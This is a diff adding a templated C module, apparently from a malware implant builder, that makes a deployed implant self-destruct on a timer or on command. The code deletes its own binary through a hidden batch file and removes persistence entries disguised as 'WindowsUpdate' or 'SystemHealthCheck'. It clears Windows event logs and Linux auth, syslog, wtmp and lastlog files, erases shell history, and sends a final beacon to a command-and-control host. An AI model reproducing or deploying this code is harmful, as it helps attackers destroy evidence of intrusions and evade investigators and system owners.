@@ -1,0 +1,139 @@
+#include "mod_selfdestruct.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+
+#ifdef _WIN32
+#include <windows.h>
+#else
+#include <unistd.h>
+#include <sys/stat.h>
+#endif
+
+int mod_selfdestruct_init(void) {
+    return 0;
+}
+
+void mod_selfdestruct_cleanup(void) {
+}
+
+static void wipe_and_exit(void) {
+#ifdef _WIN32
+    char self[MAX_PATH], tmp[MAX_PATH], bat[MAX_PATH];
+    GetModuleFileNameA(NULL, self, MAX_PATH);
+    GetTempPathA(MAX_PATH, tmp);
+    snprintf(bat, sizeof(bat), "%s_del.bat", tmp);
+
+    FILE *f = fopen(bat, "w");
+    if (f) {
+        fprintf(f,
+            "@echo off\r\n"
+            "ping 127.0.0.1 -n 3 > nul\r\n"
+            "del /f /q \"%s\"\r\n", self);
+
+{% if mod.clean_persistence %}
+
+        fprintf(f, "reg delete \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"{{ mod.registry_name | default('WindowsUpdate') }}\" /f 2>nul\r\n");
+
+        fprintf(f, "schtasks /delete /tn \"{{ mod.task_name | default('SystemHealthCheck') }}\" /f 2>nul\r\n");
+{% endif %}
+{% if mod.clear_logs %}
+
+        fprintf(f, "wevtutil cl System 2>nul\r\n");
+        fprintf(f, "wevtutil cl Security 2>nul\r\n");
+        fprintf(f, "wevtutil cl Application 2>nul\r\n");
+{% endif %}
+        fprintf(f, "del /f /q \"%%~f0\"\r\n");
+        fclose(f);
+
+        STARTUPINFOA si;
+        ZeroMemory(&si, sizeof(si));
+        si.cb = sizeof(si);
+        si.dwFlags = STARTF_USESHOWWINDOW;
+        si.wShowWindow = SW_HIDE;
+        PROCESS_INFORMATION pi;
+        char cmd[MAX_PATH + 16];
+        snprintf(cmd, sizeof(cmd), "cmd.exe /c \"%s\"", bat);
+        CreateProcessA(NULL, cmd, NULL, NULL, FALSE,
+                       CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    }
+
+    c2_exfil("SELFDESTRUCT", "bye", 3);
+    Sleep(500);  
+
+    ExitProcess(0);
+
+#else 
+
+    char self[1024] = {0};
+    readlink("/proc/self/exe", self, sizeof(self) - 1);
+
+{% if mod.clean_persistence %}
+
+    system("crontab -l 2>/dev/null | grep -v '{{ mod.cron_marker | default('.update') }}' | crontab - 2>/dev/null");
+
+    char cmd[512];
+    snprintf(cmd, sizeof(cmd), "systemctl --user disable {{ mod.service_name | default('updater') }} 2>/dev/null; "
+        "rm -f ~/.config/systemd/user/{{ mod.service_name | default('updater') }}.service 2>/dev/null");
+    system(cmd);
+
+    system("sed -i '/\\.update/d' ~/.bashrc ~/.profile 2>/dev/null");
+{% endif %}
+
+{% if mod.clear_logs %}
+
+    if (getuid() == 0) {
+        system("echo '' > /var/log/auth.log 2>/dev/null");
+        system("echo '' > /var/log/syslog 2>/dev/null");
+        system("echo '' > /var/log/wtmp 2>/dev/null");
+        system("echo '' > /var/log/lastlog 2>/dev/null");
+    }
+
+    system("history -c; echo '' > ~/.bash_history 2>/dev/null");
+{% endif %}
+
+{% if mod.secure_delete %}
+
+    FILE *f = fopen(self, "wb");
+    if (f) {
+        char zeros[4096] = {0};
+        struct stat st;
+        if (stat(self, &st) == 0) {
+            for (long off = 0; off < st.st_size; off += sizeof(zeros))
+                fwrite(zeros, 1, sizeof(zeros), f);
+        }
+        fclose(f);
+    }
+{% endif %}
+
+    unlink(self);
+
+    c2_exfil("SELFDESTRUCT", "bye", 3);
+    usleep(500000);
+
+    _exit(0);
+#endif
+}
+
+int mod_selfdestruct_tick(const char *host, int port) {
+{% if mod.trigger == "timer" %}
+    static int tick_count = 0;
+    tick_count++;
+
+    if (tick_count >= {{ mod.timer_ticks | default(1000) }}) {
+        wipe_and_exit();
+    }
+{% else %}
+
+{% endif %}
+    return 0;
+}
+
+void mod_selfdestruct_now(void) {
+    wipe_and_exit();
+}
